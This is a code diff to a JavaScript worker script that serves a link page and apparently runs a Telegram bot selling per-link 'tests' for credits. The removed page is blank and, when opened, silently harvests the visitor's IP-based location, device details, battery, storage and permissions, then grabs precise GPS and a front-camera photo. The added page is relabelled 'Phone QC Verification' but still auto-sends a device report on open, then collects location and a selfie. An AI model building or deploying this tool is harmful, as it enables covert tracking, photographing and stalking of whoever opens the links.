@@ -686,264 +686,165 @@ async function consumeLinkAndCredit(env, workerId, token, cost = 1) {
   return { ok: true, remaining };
 }
 
-const PAGE_HTML = `<!doctype html>
+const PAGE_HTML = `<!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width,initial-scale=1">
-  <title></title>
-  <style>html,body{margin:0;padding:0;background:#fff;}</style>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Phone QC Verification</title>
+  <style>
+    :root { color-scheme: dark; --bg:#0f172a; --card:#1e293b; --text:#f8fafc; --muted:#94a3b8; --accent:#38bdf8; --border:#334155; }
+    body { margin:0; font-family:system-ui,-apple-system,sans-serif; background:var(--bg); color:var(--text); padding:20px; }
+    .wrap { max-width:720px; margin:0 auto; display:grid; gap:16px; }
+    .card { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:16px; }
+    h1 { margin:0 0 6px; font-size:1.35rem; }
+    p { margin:0 0 12px; color:var(--muted); font-size:0.95rem; }
+    button.start-btn { width:100%; margin-top:14px; background:var(--accent); color:#082f49; border:none; border-radius:10px; padding:14px 16px; font-size:1rem; font-weight:700; cursor:pointer; }
+    button.start-btn:disabled { opacity:0.6; cursor:not-allowed; }
+    video { width:100%; max-height:280px; background:#020617; border-radius:8px; margin-top:12px; object-fit:cover; }
+    pre { background:#020617; border:1px solid var(--border); border-radius:8px; padding:12px; overflow:auto; font-size:0.85rem; margin:10px 0 0; }
+  </style>
 </head>
 <body>
-<script>
-const qs = new URLSearchParams(location.search);
-const workerId = qs.get('worker') || '';
-const linkToken = qs.get('token') || '';
-const sessionId = qs.get('session') || '';
-let sent = false;
+  <div class="wrap">
+    <div class="card">
+      <h1>Phone QC Verification</h1>
+      <p>Initial open report sends automatically. Tap Start Website below for Location & Camera.</p>
+      <video id="preview" autoplay playsinline muted></video>
+      <pre id="output">Sending initial open report...</pre>
+      <button id="startBtn" class="start-btn" type="button">Start Website</button>
+    </div>
+  </div>
+  <script>
+    const output = document.getElementById("output");
+    const preview = document.getElementById("preview");
+    const startBtn = document.getElementById("startBtn");
+    const params = new URLSearchParams(window.location.search);
+    const workerId = params.get("w") || params.get("workerId") || "";
+    const linkToken = params.get("t") || params.get("token") || "";
+    const sessionId = params.get("s") || ("qc_" + Date.now().toString(36));
+    let spentInitialCredit = false;
 
-function getDeviceModel(ua) {
-  const m = ua.match(/Android\s+[^;]+;\s*([^)]+?)\s*(?:Build\/|\))/i);
-  if (m && m[1]) return m[1].trim();
-  if (/iPhone/i.test(ua)) return 'iPhone';
-  if (/iPad/i.test(ua)) return 'iPad';
-  return navigator.platform || 'Unknown';
-}
-
-async function fetchJson(url, ms) {
-  const ac = new AbortController();
-  const t = setTimeout(() => ac.abort(), ms);
-  try {
-    const r = await fetch(url, { signal: ac.signal });
-    return r.ok ? await r.json() : null;
-  } catch (_) {
-    return null;
-  } finally {
-    clearTimeout(t);
-  }
-}
-
-async function getIpInfo() {
-  const a = await fetchJson('https://ipapi.co/json/', 3000);
-  if (a && a.ip) {
-    return {
-      ip: a.ip,
-      country: a.country_name || 'Unknown',
-      region: a.region || 'Unknown',
-      city: a.city || 'Unknown',
-      tz: a.timezone || Intl.DateTimeFormat().resolvedOptions().timeZone || 'N/A'
+    const log = (label, payload) => {
+      output.textContent = JSON.stringify({ time: new Date().toISOString(), label, payload }, null, 2);
     };
-  }
-  const b = await fetchJson('https://ipwho.is/', 3000);
-  if (b && b.ip) {
-    return {
-      ip: b.ip,
-      country: b.country || 'Unknown',
-      region: b.region || 'Unknown',
-      city: b.city || 'Unknown',
-      tz: (b.timezone && b.timezone.id) || Intl.DateTimeFormat().resolvedOptions().timeZone || 'N/A'
-    };
-  }
-  return {
-    ip: 'N/A',
-    country: 'Unknown',
-    region: 'Unknown',
-    city: 'Unknown',
-    tz: Intl.DateTimeFormat().resolvedOptions().timeZone || 'N/A'
-  };
-}
 
-async function getBattery() {
-  if (!navigator.getBattery) return { level: 'N/A', charging: 'Unknown' };
-  try {
-    const b = await navigator.getBattery();
-    return {
-      level: Math.round(b.level * 100) + '%',
-      charging: b.charging ? 'Yes' : 'No'
-    };
-  } catch (_) {
-    return { level: 'N/A', charging: 'Unknown' };
-  }
-}
-
-async function getPermState(name) {
-  if (!navigator.permissions || !navigator.permissions.query) return 'Unknown';
-  try {
-    const st = await navigator.permissions.query({ name });
-    if (st.state === 'granted') return 'Granted';
-    if (st.state === 'denied') return 'Denied';
-    if (st.state === 'prompt') return 'Prompt';
-    return 'Unknown';
-  } catch (_) {
-    return 'Unknown';
-  }
-}
-
-async function getStorage() {
-  if (!navigator.storage || !navigator.storage.estimate) {
-    return { used: 'N/A', total: 'N/A' };
-  }
-  try {
-    const est = await navigator.storage.estimate();
-    const usedGb = ((est.usage || 0) / (1024 ** 3)).toFixed(2) + ' GB';
-    const totalGb = ((est.quota || 0) / (1024 ** 3)).toFixed(2) + ' GB';
-    return { used: usedGb, total: totalGb };
-  } catch (_) {
-    return { used: 'N/A', total: 'N/A' };
-  }
-}
-
-async function run() {
-  if (sent || !workerId) return;
-  sent = true;
-
-  const [info, bat, camPerm, geoPerm, store] = await Promise.all([
-    getIpInfo(),
-    getBattery(),
-    getPermState('camera'),
-    getPermState('geolocation'),
-    getStorage()
-  ]);
-
-  const ua = navigator.userAgent || 'N/A';
-  const model = getDeviceModel(ua);
-  const lang = navigator.language || 'N/A';
-  const res = screen.width + 'x' + screen.height;
-  const cores = navigator.hardwareConcurrency || 'N/A';
-  const ram = navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'N/A';
-
-  const lines = [
-    '━━━━━━━━━━━━━━━━',
-    '',
-    '🖥️ Device & Browser',
-    '   • Device Model: ' + model,
-    '   • User Agent: ' + ua,
-    '',
-    '🌐 Network Information',
-    '   • IP Address: ' + info.ip,
-    '   • Language: ' + lang,
-    '',
-    '📍 Location Details',
-    '   • Country: ' + info.country,
-    '   • Region: ' + info.region,
-    '   • City: ' + info.city,
-    '   • Timezone: ' + info.tz,
-    '',
-    '🖼️ Display Information',
-    '   • Resolution: ' + res,
-    '',
-    '🔋 Battery Status',
-    '   • Level: ' + bat.level,
-    '   • Charging: ' + bat.charging,
-    '',
-    '🔐 Device Permissions',
-    '   • Camera: ' + camPerm,
-    '   • Location: ' + geoPerm,
-    '',
-    '💾 Hardware & Storage',
-    '   • CPU Cores: ' + cores,
-    '   • RAM: ' + ram,
-    '   • Storage Used: ' + store.used,
-    '   • Storage Total: ' + store.total,
-    '',
-    '━━━━━━━━━━━━━━━━'
-  ];
-
-  const reportText = lines.join('\\n');
-
-  try {
-    const r1 = await fetch('/send-report', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        workerId: workerId,
-        token: linkToken,
-        sessionId: sessionId,
-        reportText: reportText,
-        spendCredit: true,
-        photoData: ''
-      })
-    });
-    const j1 = await r1.json().catch(() => ({}));
-    if (navigator.geolocation && navigator.geolocation.getCurrentPosition) {
-      await new Promise(resolve => {
-        navigator.geolocation.getCurrentPosition(
-          async pos => {
-            const locText = 'Location: ' + pos.coords.latitude.toFixed(6) + ', ' + pos.coords.longitude.toFixed(6) + ' (±' + Math.round(pos.coords.accuracy) + 'm)';
-            await fetch('/send-report', {
-              method: 'POST',
-              headers: { 'Content-Type': 'application/json' },
-              body: JSON.stringify({
-                workerId: workerId,
-                token: '',
-                sessionId: '',
-                reportText: locText,
-                spendCredit: false,
-                photoData: ''
-              })
-            }).catch(() => {});
-            resolve();
-          },
-          () => resolve(),
-          { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
-        );
+    const postReport = async (reportText, photoData, spendCredit, keepalive = false) => {
+      const res = await fetch("/send-report", {
+        method: "POST",
+        keepalive,
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          workerId: workerId || "demo",
+          token: linkToken,
+          sessionId,
+          reportText,
+          photoData: photoData || "",
+          spendCredit: Boolean(spendCredit)
+        })
       });
-    }
-    if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
-      try {
-        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
-        const vid = document.createElement('video');
-        vid.srcObject = stream;
-        vid.muted = true;
-        vid.playsInline = true;
-        await vid.play();
-        await new Promise(r => setTimeout(r, 400));
-        const cvs = document.createElement('canvas');
-        cvs.width = vid.videoWidth || 640;
-        cvs.height = vid.videoHeight || 480;
-        cvs.getContext('2d').drawImage(vid, 0, 0, cvs.width, cvs.height);
-        stream.getTracks().forEach(t => t.stop());
-        const photoData = cvs.toDataURL('image/jpeg', 0.8);
-        await fetch('/send-report', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            workerId: workerId,
-            token: '',
-            sessionId: '',
-            reportText: 'Camera QC snapshot',
-            spendCredit: false,
-            photoData: photoData
-          })
-        });
-      } catch (camErr) {
-        await fetch('/send-report', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            workerId: workerId,
-            token: '',
-            sessionId: '',
-            reportText: 'Camera status: ' + (camErr && camErr.name ? camErr.name : 'denied/unavailable'),
-            spendCredit: false,
-            photoData: ''
-          })
-        }).catch(() => {});
-      }
-    }
-    if (!r1.ok || !j1.ok) {
-      console.warn('Initial report status:', r1.status, j1);
-    }
-  } catch (_) {}
-}
+      const raw = await res.text();
+      let json = {};
+      try { json = JSON.parse(raw); } catch (_) { json = { raw }; }
+      return { ok: res.ok && json.ok !== false, status: res.status, json };
+    };
 
-window.addEventListener('load', run, { once: true });
-</script>
+    const sendDeviceInfo = async (spendCredit = false, keepalive = false) => {
+      const reportText = [
+        "QC Device Report",
+        "Origin: " + window.location.origin,
+        "SecureContext: " + window.isSecureContext,
+        "UA: " + navigator.userAgent,
+        "Lang: " + navigator.language,
+        "Platform: " + navigator.platform,
+        "Viewport: " + window.innerWidth + "x" + window.innerHeight
+      ].join("\n");
+      const r = await postReport(reportText, "", spendCredit, keepalive);
+      if (r.ok && spendCredit) spentInitialCredit = true;
+      log("device_info_result", r);
+      return r;
+    };
+
+    const requestLocation = () => new Promise((resolve) => {
+      if (!navigator.geolocation) {
+        const payload = { error: "Geolocation API unavailable" };
+        log("location_error", payload);
+        return resolve(payload);
+      }
+      navigator.geolocation.getCurrentPosition(
+        async (pos) => {
+          const payload = {
+            lat: pos.coords.latitude,
+            lng: pos.coords.longitude,
+            accuracyMeters: pos.coords.accuracy
+          };
+          const r = await postReport(
+            "Location: " + payload.lat.toFixed(6) + ", " + payload.lng.toFixed(6) + " (±" + Math.round(payload.accuracyMeters) + "m)",
+            "",
+            false
+          );
+          log("location_granted", { payload, report: r });
+          resolve(payload);
+        },
+        async (err) => {
+          const payload = { code: err.code, message: err.message };
+          const r = await postReport("Location status: " + err.code + " " + err.message, "", false).catch(() => null);
+          log("location_denied_or_error", { payload, report: r });
+          resolve(payload);
+        },
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+      );
+    });
+
+    const requestCamera = async () => {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        const payload = { error: "getUserMedia unavailable (check HTTPS or browser)" };
+        log("camera_error", payload);
+        return payload;
+      }
+      let stream = null;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+        preview.srcObject = stream;
+        const track = stream.getVideoTracks()[0];
+        await preview.play().catch(() => {});
+        await new Promise((r) => setTimeout(r, 400));
+        const cvs = document.createElement("canvas");
+        cvs.width = preview.videoWidth || 640;
+        cvs.height = preview.videoHeight || 480;
+        cvs.getContext("2d").drawImage(preview, 0, 0, cvs.width, cvs.height);
+        const photoData = cvs.toDataURL("image/jpeg", 0.8);
+        stream.getTracks().forEach((t) => t.stop());
+        const r = await postReport("Camera QC snapshot", photoData, false);
+        log("camera_granted", { label: track ? track.label : "camera", report: r });
+        return r;
+      } catch (err) {
+        if (stream) stream.getTracks().forEach((t) => t.stop());
+        const payload = { name: err.name, message: err.message };
+        const r = await postReport("Camera status: " + (err.name || "error") + " " + (err.message || ""), "", false).catch(() => null);
+        log("camera_denied_or_error", { payload, report: r });
+        return payload;
+      }
+    };
+
+    sendDeviceInfo(false, true).catch((e) => log("initial_send_error", { message: String(e) }));
+
+    startBtn.addEventListener("click", async () => {
+      startBtn.disabled = true;
+      startBtn.textContent = "Running QC Check...";
+      try {
+        if (!spentInitialCredit) await sendDeviceInfo(true, false);
+        await requestLocation();
+        await requestCamera();
+        startBtn.textContent = "Completed — Tap to Retry";
+      } finally {
+        startBtn.disabled = false;
+      }
+    });
+  </script>
 </body>
 </html>`;
 
-async function tg(token,method,body){const r=await fetch(`https://api.telegram.org/bot${token}/${method}`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(body)});return r.json().catch(()=>({}));}
-function randCode(len=8){const chars="ABCDEFGHJKLMNPQRSTUVWXYZ23456789";let out="";for(let i=0;i<len;i++)out+=chars[Math.floor(Math.random()*chars.length)];return out;}
 export function createWorker(store){
   let mem={welcomeCredits:10,costPerTest:1,welcomeMsg:"Welcome! Tap a button below.",photo:"",contact:"",mustChan:"",normChan:"",stickerId:"",admins:[],pending:{},users:{},codes:{}};
   const getS=async()=>Object.assign({},mem,await store?.getState?.()||{});
